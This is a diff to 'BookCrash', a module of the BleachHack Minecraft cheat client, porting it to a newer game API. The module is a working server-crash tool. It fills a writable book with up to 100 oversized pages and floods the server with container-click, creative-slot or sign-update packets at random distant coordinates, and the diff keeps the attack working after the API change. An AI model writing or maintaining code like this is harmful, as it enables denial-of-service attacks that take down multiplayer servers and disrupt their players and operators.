@@ -21,13 +21,17 @@ import org.bleachhack.setting.module.SettingMode;
 import org.bleachhack.setting.module.SettingSlider;
 import org.bleachhack.setting.module.SettingToggle;
 
+import java.util.ArrayList;
+import java.util.List;
 import it.unimi.dsi.fastutil.ints.Int2ObjectMap;
 import it.unimi.dsi.fastutil.ints.Int2ObjectOpenHashMap;
+import net.minecraft.core.component.DataComponents;
+import net.minecraft.network.HashedStack;
 import net.minecraft.world.item.ItemStack;
+import net.minecraft.server.network.Filterable;
+import net.minecraft.world.item.component.WritableBookContent;
+import net.minecraft.world.level.block.entity.SignTextSlot;
 import net.minecraft.world.item.Items;
-import net.minecraft.nbt.CompoundTag;
-import net.minecraft.nbt.ListTag;
-import net.minecraft.nbt.StringTag;
 import net.minecraft.network.protocol.game.ServerboundContainerClickPacket;
 import net.minecraft.network.protocol.game.ServerboundSetCreativeModeSlotPacket;
 import net.minecraft.network.protocol.game.ServerboundSignUpdatePacket;
@@ -57,10 +61,6 @@ public class BookCrash extends Module {
 			return;
 
 		ItemStack bookObj = new ItemStack(Items.WRITABLE_BOOK);
-		ListTag list = new ListTag();
-		CompoundTag tag = new CompoundTag();
-		String author = "Bleach";
-		String title = "\n Bleachhack Owns All \n";
 
 		String size = "";
 		int pages = Math.min(getSetting(4).asSlider().getValueInt(), 100);
@@ -83,27 +83,24 @@ public class BookCrash extends Module {
 			Random rand = new Random();
 			for (int i = 0; i < getSetting(1).asSlider().getValue(); i++) {
 				mc.player.connection.send(new ServerboundSignUpdatePacket(
-						new BlockPos(rand.nextInt(29999999), rand.nextInt(29999999), rand.nextInt(29999999)),true, text, text, text, text));
+						new BlockPos(rand.nextInt(29999999), rand.nextInt(29999999), rand.nextInt(29999999)),
+						List.of(text, text, text, text), SignTextSlot.FRONT));
 			}
 		} else {
-			for (int i = 0; i < pages; i++) {
-				StringTag tString = StringTag.valueOf(size);
-				list.add(tString);
-			}
+			// 26.3: book pages are an item component, no longer loose NBT.
+			List<Filterable<String>> bookPages = new ArrayList<>();
+			for (int i = 0; i < pages; i++)
+				bookPages.add(Filterable.passThrough(size));
 
-			tag.putString("author", author);
-			tag.putString("title", title);
-			tag.put("pages", list);
-
-			bookObj.addTagElement("pages", list);
-			bookObj.setTag(tag);
+			bookObj.set(DataComponents.WRITABLE_BOOK_CONTENT, new WritableBookContent(bookPages));
 
 			for (int i = 0; i < getSetting(1).asSlider().getValue(); i++) {
 				if (getSetting(0).asMode().getMode() == 0) {
-					Int2ObjectMap<ItemStack> map = new Int2ObjectOpenHashMap<>(1);
-					map.put(0, bookObj);
+					Int2ObjectMap<HashedStack> map = new Int2ObjectOpenHashMap<>(1);
+					map.put(0, HashedStack.create(bookObj, mc.player.connection.decoratedHashOpsGenenerator()));
 
-					mc.player.connection.send(new ServerboundContainerClickPacket(0, 0, 0, 0, ContainerInput.PICKUP, bookObj, map));
+					mc.player.connection.send(new ServerboundContainerClickPacket(0, 0, (short) 0, (byte) 0, ContainerInput.PICKUP, map,
+							HashedStack.create(bookObj, mc.player.connection.decoratedHashOpsGenenerator())));
 				} else {
 					mc.player.connection.send(new ServerboundSetCreativeModeSlotPacket(0, bookObj));
 				}
